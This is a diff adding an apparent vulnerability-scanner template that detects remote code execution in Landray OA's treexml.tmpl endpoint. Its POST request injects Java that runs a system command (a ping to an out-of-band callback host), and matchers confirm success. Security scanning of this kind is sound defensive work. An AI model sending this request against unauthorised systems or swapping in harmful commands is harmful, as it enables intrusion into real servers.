@@ -1,0 +1,41 @@
+id: landray-oa-treexml-rce
+info:
+  name: Landray OA Treexml.tmpl - Remote Code Execution
+  severity: high
+  tags:
+  - landray
+  - oa
+  - treexml
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'POST /data/sys-common/treexml.tmpl HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Pragma: no-cache
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    s_bean=ruleFormulaValidate&script=try {String cmd = "ping {{interactsh-url}}";Process child = Runtime.getRuntime().exec(cmd);}
+    catch (IOException e) {System.err.println(e);}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <RestResponse><success>
+    - <confirm>
+  - type: status
+    status:
+    - 200
